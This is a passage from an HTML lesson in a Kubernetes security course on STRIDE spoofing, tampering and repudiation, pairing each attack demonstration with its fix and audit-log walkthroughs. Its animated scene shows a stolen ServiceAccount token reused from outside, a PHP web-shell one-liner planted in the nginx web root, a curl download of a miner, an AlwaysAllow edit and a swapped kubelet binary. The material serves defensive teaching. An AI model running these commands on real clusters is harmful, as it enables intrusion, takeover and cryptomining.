+  <pre class="code"><span class="pr">$ </span>kubectl create configmap test-files --from-literal=hello.txt=hi
+<span class="pr">$ </span>kubectl apply -f readonly-test.yml
+<span class="out">pod/readonly-test created</span>
+<span class="pr">$ </span>kubectl exec readonly-test -- touch /usr/share/nginx/html/shell.php
+<span class="out">touch: cannot touch '/usr/share/nginx/html/shell.php': Read-only file system
+command terminated with exit code 1</span>
+<span class="pr">$ </span>kubectl exec readonly-test -- touch /test/x
+<span class="out">touch: cannot touch '/test/x': Read-only file system</span>
+<span class="pr">$ </span>kubectl exec readonly-test -- touch /var/cache/nginx/ok &amp;&amp; echo written
+<span class="out">written</span></pre>
+  <p class="muted small">Example output. A read-only root filesystem is not required by any Pod Security Standard (lesson <a href="05-08-pod-security.html">05-08</a>), so nothing forces it: you set it per container. Writable <code>emptyDir</code> folders are still places an attacker can write; mount as few as the app needs.</p>
+
+  <h3 id="break-it">Break it → fix it</h3>
+  <div class="tryit">
+    <strong>A. Read-only root, and the app will not start</strong>
+    <pre class="code"><span class="pr">$ </span>kubectl get pod readonly-test
+<span class="out">NAME            READY   STATUS             RESTARTS      AGE
+readonly-test   0/1     CrashLoopBackOff   3 (20s ago)   70s</span>
+<span class="pr">$ </span>kubectl logs readonly-test
+<span class="out">nginx: [emerg] mkdir() "/var/cache/nginx/client_temp" failed (30: Read-only file system)</span></pre>
+    You set <code>readOnlyRootFilesystem: true</code> and nothing else. nginx creates cache folders and a PID file at start, and both paths are now read-only.
+    <b>Fix:</b> the log names the path. Mount an <code>emptyDir</code> there, apply, read the next error (<code>/var/run/nginx.pid</code>), mount the second one. Do this in testing, not in production. <span class="muted small">Example output.</span>
+  </div>
+  <div class="tryit">
+    <strong>B. A Pod's token used from outside</strong>
+    <pre class="code"><span class="pr">$ </span>TOKEN=$(kubectl exec web -- cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+<span class="pr">$ </span>kubectl --token "$TOKEN" auth whoami
+<span class="out">ATTRIBUTE                                           VALUE
+Username                                            system:serviceaccount:default:default
+Groups                                              [system:serviceaccounts system:serviceaccounts:default system:authenticated]
+Extra: authentication.kubernetes.io/pod-name        [web]</span></pre>
+    Anyone who can read one file in the container is that ServiceAccount, from anywhere that reaches the API server. What they can then do is whatever RBAC grants it.
+    <b>Fix:</b> <code>automountServiceAccountToken: false</code> on the Pod (then the <code>cat</code> fails: no such file). If the app needs the API: its own ServiceAccount with a narrow Role (lesson <a href="05-02-rbac.html">05-02</a>). Delete the Pod and the stolen token stops working at once, because it is bound to that Pod.
+    <span class="muted small">Example output. <code>--token</code> replaces the credential of your kubeconfig for this one command.</span>
+  </div>
+  <div class="tryit">
+    <strong>C. A certificate request that asks for too much</strong>
+    Section 4's <code>sky</code> request had <code>O=system:masters</code> in its subject. Approving it without reading the subject creates a cluster admin whose certificate cannot be revoked.
+    <b>Fix:</b> always decode <code>.spec.request</code> first; <code>kubectl certificate deny</code>; give the <code>approve</code> permission to very few people. If it was approved: the only real fix is to wait for its expiry or replace the cluster CA, which is why <code>expirationSeconds</code> matters.
+  </div>
+
+  <!-- ─────────────────────────────── 6 -->
+  <h2 id="repudiation">6. Repudiation: "it wasn't me"</h2>
+  <p>"Repudiation creates doubt about something. Non-repudiation provides proof about something." After an incident you must be able to prove six things. The book's list:</p>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Question</th><th>Where the answer is in an API audit event</th><th>How hard</th></tr>
+      <tr><td>What happened</td><td><code>verb</code> + <code>objectRef</code> + <code>requestURI</code></td><td>one event</td></tr>
+      <tr><td>When it happened</td><td><code>requestReceivedTimestamp</code>, <code>stageTimestamp</code></td><td>one event</td></tr>
+      <tr><td>Who made it happen</td><td><code>user.username</code>, <code>user.groups</code></td><td>one event, <b>if</b> every person has their own identity</td></tr>
+      <tr><td>Where it happened</td><td><code>sourceIPs</code>; <code>objectRef.namespace</code></td><td>one event</td></tr>
+      <tr><td>Why it happened</td><td rowspan="2">not in any single event</td><td rowspan="2">"usually requires the correlation of several events over a period of time"</td></tr>
+      <tr><td>How it happened</td></tr>
+    </table>
+  </div>
+  <p class="code-label">the book's API server audit event ("you may need to enable auditing on your API server")</p>
+  <pre class="code">{
+    "kind":"Event",
+    "apiVersion":"audit.k8s.io/v1",
+    "metadata":{ "creationTimestamp":"2022-11-11T10:10:00Z" },
+    "level":"Metadata",
+    "timestamp":"2022-11-11T10:10:00Z",
+    "auditID":"7e0cbccf-8d8a-4f5f-aefb-60b8af2d2ad5",
+    "stage":"RequestReceived",
+    "requestURI":"/api/v1/namespaces/default/persistentvolumeclaims",
+    "verb":"list",
+    "user": {
+      "username":"fname.lname@example.com",
+      "groups":[ "system:authenticated" ]
+    },
+    "sourceIPs":[ "123.45.67.123" ],
+    "objectRef": {
+      "resource":"persistentvolumeclaims",
+      "namespace":"default",
+      "apiVersion":"v1"
+    },
+    "requestReceivedTimestamp":"2022-11-11T10:10:00.123456Z",
+    "stageTimestamp":"2022-11-11T10:10:00.123456Z"
+}</pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Field</th><th>What it says</th><th>Good to know</th></tr>
+      <tr><td>kind: Event · apiVersion: audit.k8s.io/v1</td><td>an audit event</td><td>Not the <code>Event</code> of <code>kubectl get events</code> (that one is <code>events.k8s.io</code>). Audit events are lines in a file or calls to a webhook; they are not objects you can <code>kubectl get</code>.</td></tr>
+      <tr><td>level: Metadata</td><td>how much was recorded: who, what, when; no request or response body</td><td>Four levels: <code>None</code>, <code>Metadata</code>, <code>Request</code>, <code>RequestResponse</code>. Lesson <a href="05-10-isolation-iam-audit.html">05-10</a> has a picker.</td></tr>
+      <tr><td>auditID</td><td>one ID per request</td><td>The same request can produce several events (one per stage) that share this ID.</td></tr>
+      <tr><td>stage: RequestReceived</td><td>written the moment the request arrived, before it was processed</td><td>So this event has no result yet. The stage <code>ResponseComplete</code> adds <code>responseStatus.code</code> (200, 403 …). Policies usually skip <code>RequestReceived</code> and keep <code>ResponseComplete</code>.</td></tr>
+      <tr><td>requestURI · verb</td><td>the REST path and the API verb (lesson <a href="05-04-api-server-rest.html">05-04</a>)</td><td><code>list</code> on <code>…/persistentvolumeclaims</code> = <code>kubectl get pvc</code>.</td></tr>
+      <tr><td>user.username · user.groups</td><td>the authenticated identity (lesson <a href="05-01-api-request-authn.html">05-01</a>)</td><td>An e-mail address: this cluster uses an external identity provider. <code>kubernetes-admin</code> here would mean a shared admin file: who was it? Nobody can say.</td></tr>
+      <tr><td>sourceIPs</td><td>where the request came from</td><td>Behind a proxy or load balancer this can be the proxy's address.</td></tr>
+      <tr><td>objectRef</td><td>the object: resource, namespace, name, API group and version</td><td>No <code>name</code> here because <code>list</code> addresses the whole collection.</td></tr>
+      <tr><td>requestReceivedTimestamp · stageTimestamp</td><td>when the request arrived · when this stage was reached</td><td>Their difference at <code>ResponseComplete</code> is how long the request took.</td></tr>
+    </table>
+  </div>
+  <div class="grid">
+    <div class="card"><h4>Auditing is off by default</h4><p>The API server writes no audit events until you give it a policy file (<code>--audit-policy-file</code>) and a place to write to (<code>--audit-log-path</code>). Managed clouds have a switch for it. Lesson <a href="05-10-isolation-iam-audit.html">05-10</a> turns it on in kind and reads real events.</p></div>
+    <div class="card"><h4>More than the API server</h4><p>"At a minimum, you should collect audit logs from container runtimes, kubelets, and the applications running on your cluster", and from "non-Kubernetes infrastructure, such as network firewalls". The API log does not see what happens over SSH on a node.</p></div>
+    <div class="card"><h4>One secure place</h4><p>"A common way to do this is deploying an agent to all nodes via a DaemonSet": one agent Pod per node (lesson <a href="../07-beyond-the-book/07-05-daemonsets.html">07-05</a>) collects the logs and ships them. "The centralized log store must be secure. If it isn't, you won't be able to trust the logs, and their contents can be repudiated."</p></div>
+  </div>
+
+  <h3 id="auditd-event">The node's side of the story: the book's <code>auditd</code> event</h3>
+  <p>With the <code>auditctl</code> rule of section 5 in place, "starting a new container with the docker run command will generate an event like this":</p>
+  <pre class="code">type=SYSCALL msg=audit(1234567890.123:12345): arch=abc123 syscall=59 success=yes \
+exit=0 a0=12345678abca1=0 a2=abc12345678 a3=a items=1 ppid=1234 pid=12345 auid=0 \
+uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=1 comm="docker" \
+exe="/usr/bin/docker" subj=system_u:object_r:container_runtime_exec_t:s0 \
+key="audit-docker" type=CWD msg=audit(1234567890.123:12345): cwd="&#47;home&#47;firstname"\
+type=PATH msg=audit(1234567890.123:12345): item=0 name="/usr/bin/docker"\
+ inode=123456 dev=fd:00 mode=0100600 ouid=0 ogid=0 rdev=00:00...</pre>
+  <div class="table-scroll">
+    <table class="fields">
+      <tr><th>Piece</th><th>What it says</th><th>Good to know</th></tr>
+      <tr><td>type=SYSCALL … syscall=59 success=yes</td><td>a system call was made and succeeded. Number 59 on x86-64 is <code>execve</code>: "run a program"</td><td>This is the <code>x</code> of <code>-p wxa</code>.</td></tr>
+      <tr><td>msg=audit(1234567890.123:12345)</td><td>time (seconds since 1970) and an event ID</td><td>The three records (SYSCALL, CWD, PATH) share the ID: they are one event.</td></tr>
+      <tr><td>auid=0 · uid=0 · euid=0</td><td>the login user (<b>a</b>udit uid: who logged in originally) · the user · the effective user. 0 = root</td><td><code>auid</code> survives <code>sudo</code>: with personal logins it names the human. Here someone logged in as root directly: no name. That is why shared root logins defeat non-repudiation.</td></tr>
+      <tr><td>tty=pts0 · ses=1</td><td>typed in a terminal, in login session 1</td><td>A human, not a service.</td></tr>
+      <tr><td>comm="docker" · exe="/usr/bin/docker"</td><td>the command name and the program file that ran</td><td></td></tr>
+      <tr><td>subj=system_u:object_r:container_runtime_exec_t:s0</td><td>the SELinux label involved</td><td>Only on systems with SELinux.</td></tr>
+      <tr><td>key="audit-docker"</td><td>the rule's label from <code>-k</code></td><td>How you find the event again.</td></tr>
+      <tr><td>type=CWD … cwd="&#47;home&#47;firstname"</td><td>the folder the command was run from</td><td></td></tr>
+      <tr><td>type=PATH … name="/usr/bin/docker" … mode=0100600 ouid=0</td><td>the watched file: its inode, permission bits and owner at that moment</td><td>A changed mode or owner between two events is a sign of tampering.</td></tr>
+    </table>
+  </div>
+  <p>"When combined and correlated with Kubernetes' audit features, audit logs like this create a comprehensive and trustworthy picture that cannot be repudiated." The API log says <i>who asked the cluster for what</i>; the node log says <i>who did what on the machine</i>. An attacker who avoids the API (SSH to a node) still shows up in the second one.</p>
+
+  <!-- ─────────────────────────────── 7 -->
+  <h2 id="questions">7. Questions</h2>
+  <div class="grid">
+    <div class="card"><h4>Why threat-model before hardening?</h4><p>Because hardening without a model is guessing. The model tells you which of a hundred possible settings protect something an attacker would actually go for in <b>your</b> setup.</p></div>
+    <div class="card"><h4>How is spoofing different from elevation of privilege?</h4><p>Spoofing: the attacker <b>becomes</b> an existing identity and uses its normal rights. Elevation: the attacker stays who they are and gets rights they were never given. One often leads to the other.</p></div>
+    <div class="card"><h4>Where does a mesh fit?</h4><p>It answers Pod-to-Pod spoofing and tampering in transit: mTLS between Pods, with certificates issued per ServiceAccount. It does not protect the API server, etcd or the nodes.</p></div>
+    <div class="card"><h4>Why not just block all tampering?</h4><p>Someone must be able to change things: you. Root on a node can always change that node. So the realistic goal is few people, few paths, and a record of every change that the changer cannot erase.</p></div>
+    <div class="card"><h4>What does an audit log NOT prove?</h4><p>Intent ("why"), and anything done with a shared identity. It shows that the credential <code>kubernetes-admin</code> deleted the Namespace, not which of the five people holding that file did it.</p></div>
+    <div class="card"><h4>What is STRIDE NOT for?</h4><p>Scoring risk (other methods rate likelihood and impact), finding bugs in code, or passing an audit by itself. It is a way to ask questions. The answers are still your work.</p></div>
+  </div>
+
+  <!-- ─────────────────────────────── one picture -->
+  <h2 id="one-picture">One picture</h2>
+  <p>This lesson on one page: six letters, and the first three as attack and control. Each number is a step of <a href="#attack-path">the scene in section 1</a>.</p>
+  <div id="one-picture-figure"></div>
+
+  <!-- ─────────────────────────────── recap -->
+  <div class="recap">
+    <h2>Recap</h2>
+    <ul>
+      <li><b>Threat modeling</b> = finding vulnerabilities on purpose, so you can prevent and mitigate them. <b>STRIDE</b>: Spoofing, Tampering, Repudiation, Information disclosure, Denial of service, Elevation of privilege. No model covers everything.</li>
+      <li><b>Spoofing.</b> Components authenticate with certificates (mTLS); it is only as strong as the CA, so protect the CA key, approve CSRs carefully, and keep the cluster CA internal.</li>
+      <li>Pods get a ServiceAccount token: today a bound, projected token that is refreshed every hour, not a Secret (the automatic one stays valid up to a year by default, but dies with its Pod; your own <code>expirationSeconds</code> is kept). No API calls → <code>automountServiceAccountToken: false</code>. Needs a token → <code>expirationSeconds</code> and <code>audience</code>.</li>
+      <li><b>Tampering.</b> Hard to prevent, so make it evident. Targets: etcd, config files, binaries, images, running containers. TLS in transit; restricted access, checksums and file auditing (<code>auditctl -w … -p wxa -k …</code>) at rest.</li>
+      <li><code>readOnlyRootFilesystem: true</code> is a <b>container</b> field; the book's Pod-level YAML with <code>allowedHostPaths</code> (a removed PodSecurityPolicy field) is rejected today. Add <code>emptyDir</code> for the paths the app must write.</li>
+      <li><b>Repudiation.</b> Prove what, when, who, where (one audit event) and why, how (correlation). API audit events + node audit events + a secure central log store. Shared identities destroy the "who".</li>
+      <li>Threats chain into each other; defense in depth breaks the chain at several links.</li>
+    </ul>
+  </div>
+
+  <div class="callout">
+    <strong>🧪 Lab: <code>labs/05-06_stride_spoofing_tampering/</code></strong>
+    You read a Pod's default token and use it from outside the Pod, then take the token away with one line. You write the book's audience-bound token volume and read its claims. You apply the book's <code>readonly-test</code> as printed, see the API server refuse it, write the corrected one, crash nginx on a read-only root and fix it with two <code>emptyDir</code> mounts.
+    You look at the cluster CA and a certificate request on the kind control plane. <code>check.py</code> reads the three Pods and checks their token volumes and their <code>securityContext</code>.
+    <p class="muted small lab-private">The labs are part of the private course repo and aren't included on this site.</p>
+  </div>
+
+  <div class="callout book">
+    <strong>The book, chapter 16: "Threat modeling Kubernetes": "Threat modeling", "Spoofing", "Tampering", "Repudiation", "Chapter summary" (pages 251–258, 273)</strong>
+    This lesson covers the first half of the chapter with the book's manifests, its <code>auditctl</code> command, its audit event and its <code>auditd</code> event, field by field. Added here, beyond the book: the security property behind each letter, the files in <code>/etc/kubernetes/pki</code> and certificate renewal, the CertificateSigningRequest API, the claims inside a token, the precedence of <code>automountServiceAccountToken</code>, and the three break-its.
+    Changed since the book and labeled in place: tokens are projected and bound, not Secrets; the <code>readonly-test</code> manifest is invalid (corrected version given); the audit rule's target on a containerd node.
+    <p class="small"><b>Sources.</b> <i>The Kubernetes Book</i>, 2024 Edition, ch 16 ·
+      <a href="https://kubernetes.io/docs/concepts/security/service-accounts/">kubernetes.io: Service Accounts</a> ("In v1.22 and later, Kubernetes gets a short-lived, automatically rotating token using the TokenRequest API and mounts the token as a projected volume"; "In versions prior to v1.24, a permanent token was automatically created for each service account"; bound tokens; audiences) ·
+      <a href="https://kubernetes.io/docs/tasks/configure-pod-container/configure-service-account/">kubernetes.io: Configure Service Accounts for Pods</a> (<code>automountServiceAccountToken</code> on the ServiceAccount and on the Pod: the Pod's value wins; the projected token example with <code>audience: vault</code>) ·
+      <a href="https://kubernetes.io/docs/concepts/storage/projected-volumes/#serviceaccounttoken">kubernetes.io: Projected Volumes, serviceAccountToken</a> (<code>expirationSeconds</code>: default 1 hour, at least 10 minutes) ·
+      <a href="https://kubernetes.io/docs/tasks/administer-cluster/kubeadm/kubeadm-certs/">kubernetes.io: Certificate Management with kubeadm</a> (<code>check-expiration</code>, <code>renew</code>, renewal on upgrade, one-year certificates) ·
+      <a href="https://kubernetes.io/docs/reference/access-authn-authz/certificate-signing-requests/">kubernetes.io: Certificates and Certificate Signing Requests</a> (signers, approval, <code>expirationSeconds</code>) ·
+      <a href="https://kubernetes.io/docs/tasks/configure-pod-container/security-context/">kubernetes.io: Configure a Security Context</a> (<code>readOnlyRootFilesystem</code> on the container) ·
+      <a href="https://kubernetes.io/docs/concepts/security/pod-security-admission/">kubernetes.io: Pod Security Admission</a> ("Stable since Kubernetes v1.25"; replaces PodSecurityPolicy) ·
+      <a href="https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/">kubernetes.io: Auditing</a> (levels, stages, "If the flag is omitted, no events are logged") ·
+      <code>auditctl(8)</code> manual page (<code>-w</code>, <code>-p</code>, <code>-k</code>).</p>
+  </div>
+
+  <div class="next-prev">
+    <a href="05-05-api-groups-crds.html"><small>◀ Back</small>05-05 · API groups, versions, deprecation and CRDs</a>
+    <a class="next" href="05-07-stride-disclosure-dos.html"><small>Next ▶</small>05-07 · Information disclosure and denial of service</a>
+  </div>
+</main>
+
+<script src="../../assets/lab.js"></script>
+<script src="05-06-picture.js"></script>
+<script>
+  K8sLab.markCurrentNav();
+  K8sLab.wireAnimations();
+  const { $ } = K8sLab;
+
+  /* ── 1. the scene: spoofing, tampering, repudiation: each as an attack that works, then the control (K8sLab.scene) ── */
+  {
+    const S = (cls, text) => `<span class="${cls}">${text}</span>`;
+    const show = { hidden: false };
+    const nums = (s, t, r) => ({ s, t, r });
+    const bad = (value) => ({ value, tone: "fail" });
+    const DETAIL = [
+      `${S("sys", "who talks to whom, and how each proves who it is")}
+kubelet  → API server   client certificate  CN=system:node:worker, O=system:nodes
+API server → etcd       client certificate  (only the API server may talk to etcd)
+Pod      → API server   ServiceAccount token (a file in the container)
+you      → API server   your kubeconfig credential
+${S("sys", "all of it inside TLS, all certificates signed by the cluster CA")}`,
+      `${S("sys", "inside the container, after a bug in the web app:")}
+$ cat /var/run/secrets/kubernetes.io/serviceaccount/token
+${S("bad", "eyJhbGciOiJSUzI1NiIsImtpZCI6…")}
+${S("sys", "from the attacker's own machine:")}
+$ kubectl --token "$TOKEN" auth whoami
+Username  ${S("bad", "system:serviceaccount:default:default")}
+$ kubectl --token "$TOKEN" get secrets          ${S("sys", "# whatever RBAC gives that account")}`,
+      `${S("sys", "# the Pod never calls the API:")}
+spec:
+  ${S("spec", "automountServiceAccountToken: false")}
+$ kubectl exec web -- cat /var/run/secrets/kubernetes.io/serviceaccount/token
+cat: … ${S("ok", "No such file or directory")}
+${S("sys", "# a Pod that does need a token gets a narrow one:")}
+      - serviceAccountToken: { path: vault-token, ${S("spec", "expirationSeconds: 3600")}, ${S("spec", "audience: vault")} }
+${S("sys", "API server, given that token:")}  ${S("ok", "401 Unauthorized")}  ${S("sys", "(wrong audience)")}`,
+      `${S("sys", "still inside the container:")}
+$ echo '&lt;?php system($_GET["c"]); ?&gt;' > /usr/share/nginx/html/shell.php
+$ curl -o /usr/local/bin/miner https://…  &amp;&amp; chmod +x /usr/local/bin/miner
+${S("bad", "both succeed: the root filesystem is writable")}
+${S("sys", "the image in the registry is untouched; the RUNNING copy is not")}`,
+      `    securityContext:                 ${S("sys", "# of the CONTAINER")}
+      ${S("spec", "readOnlyRootFilesystem: true")}
+$ kubectl exec web -- touch /usr/share/nginx/html/shell.php
+touch: cannot touch '…/shell.php': ${S("ok", "Read-only file system")}
+${S("sys", "writable only: the emptyDir mounts the app needs (/var/cache/nginx, /var/run)")}
+${S("sys", "the book's Pod-level field + allowedHostPaths: rejected today (section 5)")}`,
+      `${S("sys", "on the node, as root (a stolen SSH key):")}
+# vi /etc/kubernetes/manifests/kube-apiserver.yaml
+    - --authorization-mode=${S("bad", "AlwaysAllow")}        ${S("sys", "# was Node,RBAC")}
+# cp /tmp/kubelet /usr/bin/kubelet                ${S("sys", "# a modified binary")}
+${S("bad", "nothing notices: files at rest are not checked by anyone")}`,
+      `${S("sys", "# on every node")}
+auditctl -w /etc/kubernetes/manifests/ -p wa  -k audit-static-pods
+auditctl -w /usr/bin/kubelet           -p wxa -k audit-kubelet
+${S("sys", "the next change produces, within seconds:")}
+type=SYSCALL … ${S("ok", "auid=1004")} uid=0 … exe="/usr/bin/vi" key="${S("ok", "audit-static-pods")}"
+type=PATH … name="/etc/kubernetes/manifests/kube-apiserver.yaml"
+${S("sys", "not prevented: made evident. An alert fires; the checksum no longer matches")}`,
+      `$ kubectl delete namespace prod
+namespace "prod" deleted
+${S("sys", "the next morning:")}
+  "Who deleted prod?"
+  ${S("bad", "kube-apiserver: no --audit-policy-file → no audit events at all")}
+  ${S("bad", "five people share the same admin kubeconfig")}
+${S("sys", "everyone can say \"it wasn't me\", and nobody can prove otherwise")}`,
+      `${S("sys", "kube-apiserver --audit-policy-file=… --audit-log-path=…     (lesson 05-10)")}
+{"kind":"Event","apiVersion":"audit.k8s.io/v1","level":"Metadata","stage":"ResponseComplete",
+ "verb":"${S("ok", "delete")}","user":{"username":"${S("ok", "sky@example.com")}","groups":["platform-team","system:authenticated"]},
+ "sourceIPs":["${S("ok", "203.0.113.24")}"],"objectRef":{"resource":"namespaces","name":"${S("ok", "prod")}"},
+ "responseStatus":{"code":200},"requestReceivedTimestamp":"${S("ok", "2026-12-01T22:14:07.311Z")}"}
+${S("sys", "shipped off the node at once: the copy in the log store is the one you trust")}`,
+    ];
+    K8sLab.scene($("stride-scene"), {
+      id: "stride", label: "An attacker and a log store outside the cluster; a control plane node with etcd and the API server; a worker node with an audit agent, the kubelet and a Pod that holds a container and its root filesystem",
+      size: { w: 624, h: 560 }, narrow: { layout: "column", gap: 92, collapse: true }, labelFit: "wrap",
+      groups: [
+        { id: "cluster", label: "Cluster", members: ["cp", "w1"] },
+        { id: "cp", label: "Control plane node", kind: "plumbing", members: ["etcd", "api"], narrow: { label: "Control plane" } },
+        { id: "w1", label: "Worker node", members: ["kubelet", "agent", "pod"] },
+        { id: "pod", label: "Pod", kind: "workload", members: ["ctr", "fs"] },
+      ],
+      nodes: [
+        { id: "atk", x: 570, y: 36, kind: "plumbing", icon: "user", label: "Attacker", sub: "outside", labelAt: "left" },
+        { id: "store", x: 70, y: 36, kind: "plumbing", icon: "db", shape: "cylinder", label: "Log store", sub: "secure, central", labelAt: "right" },
+        { id: "etcd", x: 250, y: 212, kind: "plumbing", icon: "etcd", shape: "cylinder", label: "etcd", sub: "the cluster store" },
+        { id: "api", x: 410, y: 212, kind: "plumbing", icon: "apiserver", label: "API server", sub: "kube-apiserver" },
+        { id: "kubelet", x: 70, y: 440, kind: "plumbing", icon: "kubelet", label: "kubelet", sub: "binaries, config" },
+        { id: "agent", x: 210, y: 440, kind: "plumbing", icon: "search", label: "Audit agent", sub: "auditd + shipper" },
+        { id: "ctr", x: 420, y: 440, kind: "workload", icon: "container", label: "Container", sub: "web · nginx" },
+        { id: "fs", x: 555, y: 440, kind: "workload", icon: "volume", label: "Root filesystem", sub: "the app's files" },
+      ],
+      wires: [
+        { id: "atk-api", from: "atk", to: "api", labelOffset: [40, -4] },
+        { id: "atk-ctr", from: "atk", to: "ctr", dashed: true, labelAt: 0.3, labelOffset: [34, 0] },
+        { id: "api-etcd", from: "api", to: "etcd", both: true, labelOffset: [0, -12] },
+        { id: "api-kubelet", from: "api", to: "kubelet", both: true, labelAt: 0.5, labelOffset: [-28, 0] },
+        { id: "ctr-api", from: "ctr", to: "api", labelAt: 0.5, labelOffset: [30, 0] },
+        { id: "ctr-fs", from: "ctr", to: "fs", labelOffset: [0, -12] },
+        { id: "ctr-kubelet", from: "ctr", to: "kubelet", dashed: true, labelOffset: [0, -12] },
+        { id: "kubelet-agent", from: "kubelet", to: "agent", labelOffset: [0, -12] },
+        { id: "agent-store", from: "agent", to: "store", labelAt: 0.3, labelOffset: [30, 0] },
+        { id: "api-store", from: "api", to: "store", via: [[410, 104], [150, 104]], labelAt: 0.55, labelOffset: [0, -12] },
+      ],
+      packets: {
+        id: { kind: "plumbing", label: "a request with an identity" },
+        atk: { kind: "fail", label: "the attacker's action" },
+        ctl: { kind: "spec", label: "a control you configured" },
+        rec: { kind: "actual", label: "an audit record" },
+      },
+      metrics: [
+        { id: "s", label: "Spoofing" },
+        { id: "t", label: "Tampering" },
+        { id: "r", label: "Repudiation" },
+      ],
+      detailTitle: "What it looks like", detailClass: "wire",
+      state: { nodes: { agent: { hidden: true }, store: { hidden: true } }, wires: { "atk-ctr": { hidden: true }, "ctr-kubelet": { hidden: true } } },
+      steps: [
+        { name: "Map", title: "Draw the system: who trusts whom",
+          body: ["Threat modeling starts with a picture: the components, what each one holds, and every connection.", "Each arrow carries an <b>identity</b>: a certificate for components, a token for the Pod. Each box holds something worth changing: etcd holds every object, the node holds binaries and config, the container holds your app.", "Now ask the first three STRIDE questions of this picture."],
+          metrics: nums("?", "?", "?"), detail: DETAIL[0],
+          state: { flows: [{ wire: "api-kubelet", packet: "id", count: 1, period: 3 }, { wire: "ctr-api", packet: "id", count: 1, period: 3, phase: 0.5 }, { wire: "api-etcd", packet: "id", count: 1, period: 3, phase: 0.3 }] } },
+        { name: "Spoof", tag: "problem", title: "Break it: a stolen token is a working identity",
+          body: ["The attacker finds a bug in the web app and can read files in the container. One of them is the Pod's ServiceAccount token: the kubelet mounted it there by default.", "From their own machine they send it to the API server. The API server cannot tell the difference: a valid token <b>is</b> the ServiceAccount.", "This Pod never needed to call the API. The token was pure risk."],
+          changes: [["!", "the attacker is <code>system:serviceaccount:default:default</code>"]],
+          metrics: nums(bad("works"), "?", "?"), detail: DETAIL[1],
+          state: { focus: ["atk", "ctr", "api"], nodes: { atk: { tone: "fail", badge: "has the token", badgeTone: "fail" }, ctr: { badge: "token mounted", badgeTone: "fail" }, api: { badge: "accepts it", badgeTone: "fail" } },
+            wires: { "atk-ctr": { hidden: false, tone: "fail", label: "reads a file", narrow: { label: "" } }, "atk-api": { tone: "fail", label: "the token", narrow: { label: "" } } },
+            flows: [{ wire: "-atk-ctr", packet: "atk", once: true, period: 1.4 }, { wire: "atk-api", packet: "atk", once: true, delay: 1.5, period: 1.2 }], cycle: 6 } },
+        { name: "No token", tag: "fix", title: "Fix: no token, or a short one that fits one lock",
+          body: ["<code>automountServiceAccountToken: false</code>: the file is not there. There is nothing to steal.", "A Pod that needs a token gets one with <code>expirationSeconds</code> and an <code>audience</code>: valid for an hour, and only for the one service it names.", "And the token is bound to the Pod: delete the Pod, and every copy of its token is dead."],
+          changes: [["-", "the token file in the container"], ["~", "tokens that exist: 1 hour, one audience, bound to the Pod"]],
+          metrics: nums("blocked", "?", "?"), detail: DETAIL[2],
+          state: { focus: ["atk", "ctr", "api"], nodes: { ctr: { badge: "no token", badgeTone: "actual" }, api: { badge: "rejects", badgeTone: "actual" }, atk: { badge: "nothing to send", badgeTone: "plumbing" } },
+            wires: { "atk-ctr": { hidden: false, label: "no such file", narrow: { label: "" } }, "atk-api": { label: "401", narrow: { label: "" } } },
+            flows: [{ wire: "-atk-ctr", packet: "ctl", once: true, period: 1.4 }], cycle: 6 } },
+        { name: "Tamper", tag: "problem", title: "Break it: the attacker rewrites the running app",
+          body: ["Still inside the container, the attacker writes a web shell into the site's folder and downloads a miner.", "Both work: by default a container's root filesystem is writable by its processes.", "The image in the registry is unchanged. The <b>running</b> copy is no longer what you built."],
+          changes: [["!", "<code>shell.php</code> and a miner in the container"]],
+          metrics: nums("blocked", bad("works"), "?"), detail: DETAIL[3],
+          state: { focus: ["atk", "ctr", "fs"], nodes: { atk: { tone: "fail" }, fs: { tone: "fail", badge: "changed", badgeTone: "fail" }, ctr: { badge: "no token", badgeTone: "actual" } },
+            wires: { "atk-ctr": { hidden: false, tone: "fail" }, "ctr-fs": { tone: "fail", label: "write", narrow: { label: "" } } },
+            flows: [{ path: ["atk-ctr", "ctr-fs"], packet: "atk", count: 2, period: 2.6 }] } },
+        { name: "Read-only", tag: "fix", title: "Fix: a read-only root filesystem",
+          body: ["<code>readOnlyRootFilesystem: true</code> in the <b>container's</b> <code>securityContext</code>. Every write outside a volume now fails with <code>Read-only file system</code>.", "The app gets small <code>emptyDir</code> volumes for the few paths it must write.", "The book prints this field at Pod level, next to a field of the removed PodSecurityPolicy. That manifest is rejected today; section 5 has the corrected one."],
+          changes: [["~", "root filesystem: read-only"], ["+", "<code>emptyDir</code> for <code>/var/cache/nginx</code>, <code>/var/run</code>"]],
+          metrics: nums("blocked", "blocked", "?"), detail: DETAIL[4],
+          state: { focus: ["atk", "ctr", "fs"], nodes: { fs: { badge: "read-only", badgeTone: "actual" }, ctr: { badge: "no token", badgeTone: "actual" } },
+            wires: { "atk-ctr": { hidden: false }, "ctr-fs": { label: "refused", narrow: { label: "" } } },
+            flows: [{ wire: "atk-ctr", packet: "atk", count: 1, period: 2.6 }] } },
+        { name: "Node", tag: "problem", title: "Break it: a file on the node is changed",
+          body: ["A second path: root on the node itself. Out of the container through an escape (lesson 05-08), or with no container involved at all: a stolen SSH key.", "The attacker edits a control-plane config file, or swaps the kubelet binary for a modified one.", "Root can always write these files. And nothing checks a file that just lies on a disk."],
+          changes: [["!", "node config and binaries changed, unnoticed"]],
+          metrics: nums("blocked", bad("unseen"), "?"), detail: DETAIL[5],
+          state: { focus: ["atk", "ctr", "kubelet"], nodes: { atk: { tone: "fail" }, kubelet: { tone: "fail", badge: "binary swapped", badgeTone: "fail" }, fs: { badge: "read-only", badgeTone: "actual" } },
+            groups: { w1: { tone: "fail", label: "Worker node · changed", narrow: { label: "Worker · changed" } } },
+            wires: { "atk-ctr": { hidden: false, tone: "fail", label: "to the node", narrow: { label: "" } }, "ctr-kubelet": { hidden: false, tone: "fail" } },
+            flows: [{ path: ["atk-ctr", "ctr-kubelet"], packet: "atk", count: 2, period: 2.8 }] } },
+        { name: "Evident", tag: "fix", title: "Fix: you cannot prevent it, so make it evident",
+          body: ["An audit daemon on every node watches the files that matter: <code>auditctl -w &lt;path&gt; -p wxa -k &lt;key&gt;</code>.", "Each write, run or attribute change becomes an event with the login user and the time, sent off the node at once.", "Add fewer people with node access, and checksums for binaries. The change may still happen. It can no longer happen quietly."],
